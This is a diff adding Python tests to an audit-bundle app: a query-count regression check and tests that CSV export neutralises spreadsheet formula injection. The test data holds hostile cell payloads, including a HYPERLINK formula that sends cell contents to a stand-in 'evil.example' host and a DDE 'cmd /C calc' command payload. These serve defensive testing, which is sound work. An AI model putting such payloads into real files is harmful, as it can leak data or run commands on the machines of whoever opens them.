@@ -488,3 +488,146 @@ def test_the_draft_is_shown_to_the_owner_at_home(audit):
     browser.sign_in("dana")
     home = browser.client.get("/").text
     assert "Pallas holds none of it:" in home and "attach the signed review" in home
+
+
+class Queries:
+    """Counts the statements sent to the database while it is entered."""
+
+    def __init__(self, monkeypatch):
+        import psycopg
+
+        self.n = 0
+        real = psycopg.Cursor.execute
+
+        def counted(cur, *a, **kw):
+            self.n += 1
+            return real(cur, *a, **kw)
+
+        monkeypatch.setattr(psycopg.Cursor, "execute", counted)
+
+
+def _put_many(service, n, start):
+    from pallas.model import Op
+
+    ops = []
+    for i in range(start, start + n):
+        did = f"doc_pol_filler_{i}"
+        ops += [
+            Op(
+                op="put",
+                kind="document",
+                id=did,
+                data={"kind": "policy", "title": f"Filler {i}", "owner": "dana", "version": 1},
+            ),
+            Op(
+                op="put",
+                kind="document_version",
+                id=f"{did}@1",
+                data={
+                    "document_id": did,
+                    "version": 1,
+                    "effective_from": "2026-11-15",
+                    "approved_by": "anton",
+                    "statements": {},
+                    "markdown": "# Filler\n",
+                },
+            ),
+            Op(
+                op="put",
+                kind="acknowledgement",
+                id=f"p{i}@example.com|{did}",
+                data={
+                    "person": f"p{i}@example.com",
+                    "document_id": did,
+                    "version": 1,
+                    "on": "2026-11-20",
+                },
+            ),
+        ]
+    with service.store.transaction() as tx:
+        tx.append("scenario", PLATFORM, "filler", ops=ops)
+
+
+def test_the_package_takes_as_many_queries_however_much_it_holds(audit, monkeypatch):
+    """Issue #30: reading the package once per document, acknowledgement or
+    system made it slower with every one of them."""
+    aid = audit.audit_id
+    q = Queries(monkeypatch)
+
+    def count(audit_id=aid):
+        q.n = 0
+        audit.get_audit_bundle(agent(ANN), audit_id)
+        return q.n
+
+    _put_many(audit, 1, 0)
+    small = count()
+    _put_many(audit, 2, 1)
+    assert count() == small
+    _put_many(audit, 30, 3)
+    bundle = audit.get_audit_bundle(agent(ANN), aid)
+    assert bundle["manifest"]["counts"]["documents"] >= 33
+    assert count() == small
+
+    # Three systems cost what one does.
+    three = draft(audit, system_ids=["sys_pay", "sys_wiki", "sys_lab"], idempotency_key="three")
+    audit.commit_audit(person("gia"), three["audit_id"])
+    assert count(three["audit_id"]) == small
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        '=HYPERLINK("https://evil.example/?"&A1,"Click")',
+        "+1+cmd|' /C calc'!A0",
+        "-2+3",
+        "@SUM(A1:A9)",
+        "\t=1+1",
+        "\r=1+1",
+        "  =1+1",
+        "\u00a0=1+1",
+        "\uff1d1+1",
+    ],
+)
+def test_a_csv_cell_a_spreadsheet_would_run_is_kept_as_text(text):
+    """Issue #31."""
+    from pallas.auditbundle import _cell
+
+    assert _cell(text) == "'" + text
+
+
+def test_ordinary_csv_cells_are_left_as_they_are():
+    from pallas.auditbundle import _cell
+
+    for value, shown in [
+        ("Please provide the MFA policy.", "Please provide the MFA policy."),
+        ("2026-12-01", "2026-12-01"),
+        (-3, "-3"),
+        (None, ""),
+        ({"a": 1}, '{"a": 1}'),
+        ("Payments (tier 1)", "Payments (tier 1)"),
+    ]:
+        assert _cell(value) == shown
+
+
+def test_an_auditors_formula_reaches_the_bundle_as_text(audit):
+    import csv
+    import io
+    import zipfile
+
+    audit.raise_evidence_request(
+        agent(ANN),
+        audit.audit_id,
+        system_id="sys_pay",
+        sub_control_id=audit.any_sub,
+        request='=HYPERLINK("https://evil.example/?"&A1,"See the policy")',
+        rationale="r",
+        idempotency_key="evil",
+    )
+    bundle = audit.get_audit_bundle(agent(ANN), audit.audit_id)
+    with zipfile.ZipFile(io.BytesIO(bundle["content"])) as z:
+        [name] = [n for n in z.namelist() if n.endswith("evidence_requests.csv")]
+        rows = list(csv.DictReader(io.StringIO(z.read(name).decode())))
+        raw = [n for n in z.namelist() if n.endswith("package.json")]
+        package = z.read(raw[0]).decode()
+    assert rows[0]["request"].startswith("'=HYPERLINK(")
+    assert '"request": "=HYPERLINK(' in package  # the JSON keeps it as written
